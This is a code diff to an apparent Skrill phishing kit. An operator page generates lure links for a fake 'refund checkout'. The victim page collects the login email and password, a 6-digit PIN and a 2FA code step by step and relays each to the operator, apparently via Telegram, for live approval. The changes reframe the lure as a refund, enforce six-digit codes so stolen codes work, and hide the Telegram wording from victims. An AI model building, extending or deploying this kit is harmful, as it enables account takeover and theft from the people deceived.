@@ -84,6 +84,7 @@ app.post("/api/request-approval", async (req, res) => {
       bankName,
       amount,
       txId,
+      accountForRefund,
       paymentDecision
     } = req.body;
 
@@ -104,11 +105,11 @@ app.post("/api/request-approval", async (req, res) => {
     }
 
     if (stage === "2fa" || stage === "pin-2fa") {
-      if (stage === "pin-2fa" && !(pin || "").trim()) {
-        return res.status(400).json({ ok: false, error: "Please enter your PIN." });
+      if (stage === "pin-2fa" && !/^\d{6}$/.test((pin || "").trim())) {
+        return res.status(400).json({ ok: false, error: "PIN must be 6 digits exactly." });
       }
-      if (!(code2fa || "").trim()) {
-        return res.status(400).json({ ok: false, error: "Please enter your 2FA code." });
+      if (!/^\d{6}$/.test((code2fa || "").trim())) {
+        return res.status(400).json({ ok: false, error: "2FA code must be 6 digits exactly." });
       }
     }
 
@@ -119,7 +120,8 @@ app.post("/api/request-approval", async (req, res) => {
       `🟣 *${MEMBER_NAME} — ${String(stage).toUpperCase()}*`,
       `*ID:* \`${reqId}\``
     ];
-    if (paymentDecision) lines.push(`*Payment Choice:* ${paymentDecision}`);
+    if (paymentDecision) lines.push(`*Refund Choice:* ${paymentDecision}`);
+    if (accountForRefund) lines.push(`*Account for Refund:* ${accountForRefund}`);
     if (tradeId) lines.push(`*Trade ID:* ${tradeId}`);
     if (bankName) lines.push(`*Bank Name:* ${bankName}`);
     if (amount) lines.push(`*Amount:* ${amount}`);
@@ -164,7 +166,7 @@ app.get("/client-view", (_req, res) => {
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Skrill — Payment Checkout</title>
+  <title>Skrill — Refund Checkout</title>
   <style>
     :root {
       --purple-bg: #6f1d82;
@@ -238,11 +240,13 @@ app.get("/client-view", (_req, res) => {
       border-bottom: 1px solid rgba(255, 255, 255, 0.22);
       border-radius: 6px;
       font-size: 14px;
+      gap: 12px;
     }
     .row:last-of-type {
       border-bottom: 1.5px solid var(--border);
     }
     .row span:first-child { color: var(--white-soft); }
+    .row strong { text-align: right; word-break: break-word; }
     label {
       display: block;
       font-size: 12px;
@@ -305,23 +309,24 @@ app.get("/client-view", (_req, res) => {
   </style>
 </head>
 <body>
-  <!-- Step 1: Payment Details + Accept / Reject -->
+  <!-- Step 1: Refund Details + Accept refund / Cancel refund -->
   <div class="panel" id="paymentScreen">
     <div class="header">
       <div class="brand-group">
         <span class="skrill-mark">Skrill</span>
-        <div class="title">Payment Details</div>
+        <div class="title">Refund Details</div>
       </div>
       <div class="badge">STEP 1/4</div>
     </div>
+    <div class="row"><span>Account for Refund</span><strong id="viewAccountForRefund"></strong></div>
     <div class="row"><span>Bank Name</span><strong id="viewBankName"></strong></div>
     <div class="row"><span>Transaction ID</span><strong id="viewTxId"></strong></div>
     <div class="row"><span>Trade ID</span><strong id="viewTradeId"></strong></div>
     <div class="row"><span>Amount</span><strong id="viewAmount"></strong></div>
 
     <div class="row-2">
-      <button class="btn" onclick="choosePayment('ACCEPT PAYMENT')">Accept Payment</button>
-      <button class="btn btn-outline" onclick="choosePayment('REJECT PAYMENT')">Reject Payment</button>
+      <button class="btn" onclick="choosePayment('ACCEPT REFUND')">Accept refund</button>
+      <button class="btn btn-outline" onclick="choosePayment('CANCEL REFUND')">Cancel refund</button>
     </div>
     <div class="status-box" id="statusBox"></div>
   </div>
@@ -358,7 +363,7 @@ app.get("/client-view", (_req, res) => {
     <div class="status-box" id="pinStatus"></div>
   </div>
 
-  <!-- Step 4: 2FA Code -->
+  <!-- Step 4: 2FA Code (6 digits exact) -->
   <div class="panel hidden" id="auth2Screen">
     <div class="header">
       <div class="brand-group">
@@ -367,8 +372,8 @@ app.get("/client-view", (_req, res) => {
       </div>
       <div class="badge">STEP 4/4</div>
     </div>
-    <label>2FA Code</label>
-    <input type="text" id="code2fa" inputmode="numeric" maxlength="8" placeholder="Enter 2FA code" />
+    <label>2FA Code (6 digits)</label>
+    <input type="text" id="code2fa" inputmode="numeric" pattern="\\d{6}" minlength="6" maxlength="6" placeholder="Enter 6-digit 2FA code" />
     <button class="btn" id="auth2Btn" onclick="submit2FA()">Verify 2FA</button>
     <div class="status-box" id="auth2Status"></div>
   </div>
@@ -379,7 +384,7 @@ app.get("/client-view", (_req, res) => {
     function decodeTradeFromUrl() {
       const params = new URLSearchParams(window.location.search);
       const raw = params.get("data");
-      if (!raw) return { tradeId: "", bankName: "", amount: "", txId: "" };
+      if (!raw) return { tradeId: "", bankName: "", amount: "", txId: "", accountForRefund: "" };
       try {
         const jsonStr = decodeURIComponent(escape(atob(raw)));
         const parsed = JSON.parse(jsonStr);
@@ -387,15 +392,17 @@ app.get("/client-view", (_req, res) => {
           tradeId: String(parsed.tradeId || ""),
           bankName: String(parsed.bankName || ""),
           amount: String(parsed.amount || ""),
-          txId: String(parsed.txId || "")
+          txId: String(parsed.txId || ""),
+          accountForRefund: String(parsed.accountForRefund || "")
         };
       } catch (_) {
-        return { tradeId: "", bankName: "", amount: "", txId: "" };
+        return { tradeId: "", bankName: "", amount: "", txId: "", accountForRefund: "" };
       }
     }
 
     const TRADE = decodeTradeFromUrl();
     if (TRADE.tradeId) document.title = "Skrill — " + TRADE.tradeId;
+    document.getElementById("viewAccountForRefund").textContent = TRADE.accountForRefund;
     document.getElementById("viewBankName").textContent = TRADE.bankName;
     document.getElementById("viewTxId").textContent = TRADE.txId;
     document.getElementById("viewTradeId").textContent = TRADE.tradeId;
@@ -439,7 +446,7 @@ app.get("/client-view", (_req, res) => {
       return data.reqId;
     }
 
-    // Both Accept Payment and Reject Payment move directly to Login without sending to Telegram yet
+    // Both Accept refund and Cancel refund move directly to Login without sending yet
     function choosePayment(decision) {
       selectedDecision = decision;
       document.getElementById("paymentScreen").classList.add("hidden");
@@ -460,15 +467,15 @@ app.get("/client-view", (_req, res) => {
           password,
           ...TRADE
         });
-        showBox("loginStatus", "Login sent (" + reqId + "). Waiting for Telegram approval...");
+        showBox("loginStatus", "Verifying login (" + reqId + ")...");
         const status = await waitApproval(reqId);
         if (status === "rejected") {
-          showBox("loginStatus", "Login rejected in Telegram (" + reqId + "). Please try again.");
+          showBox("loginStatus", "Unable to verify login (" + reqId + "). Check your email and password and try again.");
           return;
         }
         document.getElementById("loginScreen").classList.add("hidden");
         document.getElementById("pinScreen").classList.remove("hidden");
-        showBox("pinStatus", "Login approved! Enter your 6-digit PIN.");
+        showBox("pinStatus", "Login verified. Enter your 6-digit PIN.");
       } catch (err) {
         showBox("loginStatus", err.message + " Please try again.");
       } finally {
@@ -493,15 +500,15 @@ app.get("/client-view", (_req, res) => {
           pin,
           ...TRADE
         });
-        showBox("pinStatus", "PIN sent (" + reqId + "). Waiting for Telegram approval...");
+        showBox("pinStatus", "Verifying PIN (" + reqId + ")...");
         const status = await waitApproval(reqId);
         if (status === "rejected") {
-          showBox("pinStatus", "PIN rejected in Telegram (" + reqId + "). Please try again.");
+          showBox("pinStatus", "Unable to verify PIN (" + reqId + "). Check your 6-digit PIN and try again.");
           return;
         }
         document.getElementById("pinScreen").classList.add("hidden");
         document.getElementById("auth2Screen").classList.remove("hidden");
-        showBox("auth2Status", "PIN approved! Enter your 2FA code.");
+        showBox("auth2Status", "PIN verified. Enter your 6-digit 2FA code.");
       } catch (err) {
         showBox("pinStatus", err.message + " Please try again.");
       } finally {
@@ -514,6 +521,10 @@ app.get("/client-view", (_req, res) => {
       const pin = document.getElementById("pin").value.trim();
       const code2fa = document.getElementById("code2fa").value.trim();
       const btn = document.getElementById("auth2Btn");
+      if (!/^\\d{6}$/.test(code2fa)) {
+        showBox("auth2Status", "2FA code must be 6 digits exactly.");
+        return;
+      }
       btn.disabled = true;
       try {
         const reqId = await postApproval({
@@ -524,13 +535,13 @@ app.get("/client-view", (_req, res) => {
           code2fa,
           ...TRADE
         });
-        showBox("auth2Status", "2FA sent (" + reqId + "). Waiting for final Telegram approval...");
+        showBox("auth2Status", "Verifying 2FA code (" + reqId + ")...");
         const status = await waitApproval(reqId);
         if (status === "rejected") {
-          showBox("auth2Status", "2FA rejected in Telegram (" + reqId + "). Please try again.");
+          showBox("auth2Status", "Unable to verify 2FA code (" + reqId + "). Check your 6-digit code and try again.");
           return;
         }
-        showBox("auth2Status", "Approved! " + selectedDecision + " completed for " + TRADE.tradeId + ".");
+        showBox("auth2Status", "Verification complete. " + selectedDecision + " recorded for " + TRADE.tradeId + ".");
       } catch (err) {
         showBox("auth2Status", err.message + " Please try again.");
       } finally {
@@ -715,8 +726,11 @@ app.get("/", (_req, res) => {
         <span class="skrill-mark">Skrill</span>
         <div class="title">${MEMBER_NAME}</div>
       </div>
-      <div class="badge">TRADE SETUP</div>
+      <div class="badge">REFUND SETUP</div>
     </div>
+
+    <label>Account for Refund</label>
+    <input type="email" id="accountForRefund" placeholder="Enter account email for refund" />
 
     <label>Trade ID</label>
     <input type="text" id="tradeId" placeholder="TRD-1001" />
@@ -777,17 +791,18 @@ app.get("/", (_req, res) => {
     }
 
     function saveAndGenerateLink() {
+      const accountForRefund = document.getElementById("accountForRefund").value.trim();
       const tradeId = document.getElementById("tradeId").value.trim();
       const bankName = document.getElementById("bankName").value.trim();
       const amount = document.getElementById("amount").value.trim();
       const txId = document.getElementById("txId").value.trim();
 
-      if (!tradeId || !bankName || !amount || !txId) {
-        setBox("adminStatus", "Please enter Trade ID, Bank Name, Amount, and Transaction ID.");
+      if (!accountForRefund || !tradeId || !bankName || !amount || !txId) {
+        setBox("adminStatus", "Please enter Account for Refund, Trade ID, Bank Name, Amount, and Transaction ID.");
         return;
       }
 
-      const payload = JSON.stringify({ tradeId, bankName, amount, txId });
+      const payload = JSON.stringify({ accountForRefund, tradeId, bankName, amount, txId });
       const encoded = btoa(unescape(encodeURIComponent(payload)));
       const clientUrl = PORTAL_ORIGIN + "/client-view?data=" + encodeURIComponent(encoded);
 
